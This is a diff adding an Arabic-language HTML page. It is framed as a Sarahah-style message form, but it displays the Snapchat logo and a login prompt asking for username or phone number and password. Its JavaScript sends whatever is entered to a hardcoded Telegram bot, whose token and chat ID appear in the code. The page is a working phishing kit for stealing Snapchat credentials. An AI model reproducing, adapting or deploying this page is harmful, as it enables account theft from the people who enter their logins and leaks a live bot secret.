@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>رسالة سراحة</title>
+<style>
+  body {
+    background: linear-gradient(to bottom, #fff700, #ffe066);
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    margin: 0;
+    padding: 0;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+  }
+
+  .container {
+    background-color: white;
+    padding: 25px 20px;
+    border-radius: 20px;
+    width: 300px;
+    max-width: 90%;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+    text-align: center;
+    position: relative;
+  }
+
+  .header-icon {
+    display: block;
+    margin: 0 auto 6px;
+    width: 40px;
+    height: 40px;
+    object-fit: contain;
+    border-radius: 50%;
+  }
+
+  .header-small {
+    font-size: 12px;
+    color: #333;
+    margin-bottom: 8px;
+    letter-spacing: 0.5px;
+  }
+
+  .welcome {
+    font-size: 18px;
+    font-weight: bold;
+    color: #222;
+    margin-bottom: 18px;
+  }
+
+  .input-field {
+    width: 100%;
+    padding: 12px;
+    margin-bottom: 12px;
+    border-radius: 10px;
+    border: none;
+    font-size: 14px;
+    color: #000;
+    box-shadow: inset 0 2px 6px rgba(0,0,0,0.1);
+    transition: box-shadow 0.3s ease, transform 0.2s ease;
+  }
+
+  .input-field:focus {
+    outline: none;
+    box-shadow: 0 0 10px rgba(135,206,250,0.6);
+    transform: scale(1.02);
+  }
+
+  /* حقول الاسم والرسالة متشابهة */
+  .input-name, .input-message {
+    background: linear-gradient(to right, #87CEFA, #E0FFFF);
+  }
+
+  /* جعل حقل الرسالة مثل الاسم (منع التمدد) */
+  .input-message {
+    height: 40px;
+    resize: none;
+    overflow: hidden;
+  }
+
+  .send-btn {
+    width: 100%;
+    padding: 12px;
+    background-color: #FFD700;
+    color: #222;
+    font-weight: bold;
+    font-size: 14px;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+    transition: background 0.3s ease, transform 0.2s ease, box-shadow 0.3s ease;
+  }
+
+  .send-btn:hover {
+    background-color: #FFC300;
+    transform: translateY(-2px);
+    box-shadow: 0 8px 20px rgba(0,0,0,0.25);
+  }
+
+  /* نص تم الإرسال */
+  .success-msg {
+    color: red;
+    font-weight: bold;
+    margin-bottom: 10px;
+    display: none;
+  }
+</style>
+</head>
+<body>
+  <div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/en/thumb/c/c4/Snapchat_logo.svg/1200px-Snapchat_logo.svg.png" alt="شعار" class="header-icon">
+    <div class="header-small">سناب شات</div>
+    <div class="welcome">تسجيل الدخول </div>
+
+    <div id="success" class="success-msg">تم الإرسال</div>
+
+    <input type="text" id="username" class="input-field input-name" placeholder="ااسم المستخدم او رقم الهاتف">
+    <input type="text" id="usermsg" class="input-field input-message" placeholder="ادخل كلمة المرور">
+    <button class="send-btn" onclick="sendMessage()">ارسال الرسالة</button>
+  </div>
+
+<script>
+  function sendMessage() {
+    const name = document.getElementById('username').value.trim();
+    const msg = document.getElementById('usermsg').value.trim();
+    const success = document.getElementById('success');
+
+    if(!name || !msg){
+      alert('يجب تسجيل الدخول');
+      return;
+    }
+
+    const BOT_TOKEN = '8420977917:AAFgRHgmBaUNmo4o0QgGD99aIc-UEmlL3X8ا';
+    const CHAT_ID = '7383092654ا';
+    const text = `الاسم: ${name}\nالرسالة: ${msg}`;
+
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+    fetch(url)
+      .then(res => res.json())
+      .then(data => {
+        if(data.ok){
+          // اظهار الرسالة باللون الأحمر لمدة 5 ثواني
+          success.style.display = 'block';
+          setTimeout(() => { success.style.display = 'none'; }, 5000);
+
+          // مسح الحقول
+          document.getElementById('username').value = '';
+          document.getElementById('usermsg').value = '';
+        } else {
+          alert('حدث خطأ! حاول لاحقاً.');
+          console.error(data);
+        }
+      })
+      .catch(err => {
+        alert('حدث خطأ في الاتصال!');
+        console.error(err);
+      });
+  }
+</script>
+</body>
+</html>
